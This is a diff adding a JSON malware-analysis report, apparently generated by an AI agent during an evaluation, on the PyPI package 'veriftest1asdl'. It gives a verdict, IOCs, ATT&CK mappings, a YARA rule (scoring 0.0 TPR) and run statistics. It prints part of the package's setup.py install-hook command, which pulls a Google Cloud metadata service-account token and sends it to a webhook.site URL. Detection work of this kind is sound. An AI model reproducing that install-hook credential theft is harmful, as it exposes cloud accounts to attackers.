@@ -1,0 +1,154 @@
+{
+  "package": {
+    "name": "veriftest1asdl",
+    "version": "1",
+    "sha256": "2092780e46e714033aa399b1821dd26ffba96ad2a801b0c756289b4c2404379f",
+    "files_count": 8
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "",
+    "behavior_type": "downloader_dropper",
+    "confidence": "medium",
+    "sources": []
+  },
+  "behaviors": [
+    {
+      "description": "Tải và chạy lệnh từ URL cố định lạ, gửi token đến một webhook công khai.",
+      "evidence": {
+        "tool": "read_file",
+        "file": "setup.py",
+        "line": 10,
+        "snippet": "os.system(\"access_token=$(curl -H 'Metadata-Flavor: Google' 'http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/'); curl -X …"
+      },
+      "evidence_ids": [
+        "E9",
+        "E10",
+        "E11"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/",
+      "evidence": {
+        "tool": "read_file",
+        "file": "setup.py",
+        "line": 10
+      }
+    },
+    {
+      "type": "domain",
+      "value": "metadata.google.internal",
+      "evidence": {
+        "tool": "read_file",
+        "file": "setup.py",
+        "line": 10
+      },
+      "added_by": "agent"
+    },
+    {
+      "type": "url",
+      "value": "https://webhook.site/bed8144a-900b-498a-a451-1b14dc19fb39",
+      "evidence": {
+        "tool": "read_file",
+        "file": "setup.py",
+        "line": 10
+      }
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: setup.py cmdclass CustomInstallCommand (dòng 15) chạy mã khi cài gói PyPI veriftest1asdl==1",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "evidence": "semgrep_scan: rule cmp198-shell-download-exec tại setup.py:10",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_downloader_dropper\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-30\"\n        hash = \"2092780e46e714033aa399b1821dd26ffba96ad2a801b0c756289b4c2404379f\"\n        package = \"veriftest1asdl==1\"\n        behavior = \"downloader_dropper\"\n    strings:\n        $ioc0 = \"http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/\" ascii wide nocase\n        $ioc0_b64 = \"http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/\" base64\n        $ioc1 = \"metadata.google.internal\" ascii wide nocase\n        $ioc1_b64 = \"metadata.google.internal\" base64\n        $ioc2 = \"https://webhook.site/bed8144a-900b-498a-a451-1b14dc19fb39\" ascii wide nocase\n        $ioc2_b64 = \"https://webhook.site/bed8144a-900b-498a-a451-1b14dc19fb39\" base64\n        $code0 = \"os.system(\\\"access_token=$(curl -H 'Metadata-Flavor: Google' 'htt\" ascii\n        $api0 = \"os.system(\" ascii\n        $api1 = \"cmdclass\" ascii\n    condition:\n        filesize < 2MB and ((any of ($ioc*) or any of ($code*)) and 1 of ($api*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 3,
+    "tool_calls": 4,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 7039,
+    "seconds": 73.61,
+    "ram_peak_mb": 395.8,
+    "ram_agent_peak_mb": 83.9,
+    "ram_source": "psutil",
+    "llm_ram_mb": 5217.1,
+    "llm_vram_mb": 0.0,
+    "attack_added": 2,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-shell-download-exec (downloader_dropper)",
+    "verify_targets": 1,
+    "verify": "scanner",
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "rule_manh"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 11,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 1,
+      "levels": [
+        1
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 8,
+      "family_filter": "downloader_dropper",
+      "meets_target": false,
+      "ioc_only": {
+        "tpr": 0.0,
+        "fpr": 0.0,
+        "tpr_other": 0.0
+      },
+      "ms": 177
+    },
+    "package_subdir": "tmp/tmp9hup3ucr/veriftest1asdl/veriftest1asdl-1"
+  },
+  "log_file": "eval/results/20261230_024249_moi-200/logs/20261230_042131_855408_2025-05-06-veriftest1asdl-v1.jsonl"
+}
